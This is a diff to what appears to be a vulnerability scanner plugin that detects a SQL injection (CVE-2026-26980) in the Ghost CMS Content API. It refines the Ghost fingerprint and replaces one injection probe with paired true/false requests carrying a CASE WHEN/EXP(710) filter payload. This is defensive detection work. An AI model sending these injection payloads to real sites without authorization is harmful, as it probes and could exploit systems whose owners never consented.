@@ -9,7 +9,7 @@ info: {
   type: VULN_DETECTION
   name: "GhostCMS_CVE_2026_26980"
   author: "mahajansanjay"
-  version: "1.2"
+  version: "1.3"
 }
 
 finding: {
@@ -31,9 +31,7 @@ finding: {
   }
 }
 
-config: {
-  debug: true
-}
+config: {}
 
 ###########
 # ACTIONS #
@@ -57,7 +55,8 @@ actions: {
       }
       expect_any: {
         conditions: [
-          { body: {} contains: "Ghost" }
+          { body: {} contains: "content=\"Ghost" },
+          { body: {} contains: "data-ghost=" }
         ]
       }
     }
@@ -65,10 +64,41 @@ actions: {
 }
 
 actions: {
-  name: "test_content_api_sqli"
+  name: "get_active_slug"
   http_request: {
     method: GET
-    uri: "/ghost/api/content/posts/?key={{ content_key }}&limit=1&filter=slug:[%27||CASE+WHEN+1=0+THEN+0+ELSE+EXP(710)+END||%27,coming-soon]"
+    uri: "/ghost/api/content/posts/?key={{ content_key }}&limit=1"
+    response: {
+      http_status: 200
+      extract_any: {
+        patterns: [
+          {
+            variable_name: "post_slug"
+            regexp: '"slug":"([^"]+)"'
+            from_body: {}
+          }
+        ]
+      }
+    }
+  }
+}
+
+actions: {
+  name: "test_content_api_sqli_true"
+  http_request: {
+    method: GET
+    uri: "/ghost/api/content/posts/?key={{ content_key }}&limit=1&filter=slug:[%27||CASE+WHEN+1=1+THEN+0+ELSE+EXP(710)+END||%27,{{ post_slug }}]"
+    response: {
+      http_status: 200
+    }
+  }
+}
+
+actions: {
+  name: "test_content_api_sqli_false"
+  http_request: {
+    method: GET
+    uri: "/ghost/api/content/posts/?key={{ content_key }}&limit=1&filter=slug:[%27||CASE+WHEN+1=0+THEN+0+ELSE+EXP(710)+END||%27,{{ post_slug }}]"
     response: {
       http_status: 500
       expect_any: {
@@ -88,6 +118,8 @@ actions: {
 workflows: {
   actions: [
     "fingerprint_ghost",
-    "test_content_api_sqli"
+    "get_active_slug",
+    "test_content_api_sqli_true",
+    "test_content_api_sqli_false"
   ]
 }
